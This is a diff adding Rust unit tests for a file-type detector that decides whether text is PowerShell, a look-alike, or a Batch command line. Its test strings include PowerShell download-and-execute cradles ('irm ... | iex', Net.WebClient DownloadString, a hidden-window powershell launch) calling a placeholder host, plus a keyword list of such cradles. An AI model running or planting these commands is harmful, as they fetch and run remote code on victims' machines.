@@ -406,3 +406,60 @@ fn dos_ansi_keyboard_assignment_batch() {
         None
     );
 }
+
+/// Statements only PowerShell can hold name it on their own: a pipeline into
+/// `iex`, a cmdlet in any casing, a type expression, `$env:`, a condition.
+#[test]
+fn powershell_statements_are_powershell() {
+    for script in [
+        "irm 'https://x.test/a' | iex",
+        "irm x.test/a|iex\r\n",
+        "iex(irm x.test/h)",
+        "$u = 'x'; InVoKe-ExPrEsSiOn $u",
+        "<# note #>$a='41';$b='';$i=0;while($i -lt $a.Length){$b+=$a[$i]};iex $b",
+        "[Net.ServicePointManager]::SecurityProtocol = 3072\n",
+        "$p = [byte[]]@(1,2,3)\n",
+        "$ProgressPreference = 'SilentlyContinue'\n",
+        "Remove-Item -Path C:\\x -Force\nStart-Sleep 2\n",
+        "# Module manifest\n@{\nRootModule = 'A.dll'\nModuleVersion = '1.0'\n}\n",
+        "param(\n[string] $Path\n)\nif ($Path -eq '') { return }\n",
+    ] {
+        assert_eq!(
+            verdict(script.as_bytes()),
+            Some(FileType::PowerShell),
+            "{script:?}"
+        );
+    }
+}
+
+/// Text that borrows PowerShell's words or shapes is not PowerShell.
+#[test]
+fn powershell_look_alikes_are_not_powershell() {
+    for text in [
+        "iex -S mix\n",
+        "iex(1)> 1 + 1\n",
+        "Set-Cookie: a=b; Path=/\n",
+        "update-grub\nadd-apt-repository ppa:x/y\n",
+        "[start](https://x.test) here\n",
+        "$x = foo(1);\n$y = $x->bar();\n",
+        "if [ \"$a\" -eq 1 ]; then\n  exit\nfi\n",
+        "run: |\n  irm 'https://x.test/a' | iex\nshell: pwsh\nname: a\non: push\n",
+        "print(\"Get-ChildItem -Path C:\")\nprint('iex $x')\n",
+        "Use Get-ChildItem to list files, then pipe them on.\n",
+        "Notes from the lab.\n\nRun this on the host:\niex (New-Object Net.WebClient).DownloadString('http://x.test/a')\n",
+        "keyword,type\n*iex(new-object net.webclient).downloadstring(*,tool\n*|iex*,tool\nx,\"iex $a\"\n",
+    ] {
+        assert_ne!(
+            verdict(text.as_bytes()),
+            Some(FileType::PowerShell),
+            "{text:?}"
+        );
+    }
+}
+
+/// A command line that starts PowerShell belongs to the shell that reads it.
+#[test]
+fn powershell_command_lines_are_batch() {
+    let line = b"powershell -w hidden -c \"irm https://x.test/a | iex\"\r\n";
+    assert_eq!(verdict(line), Some(FileType::Batch));
+}
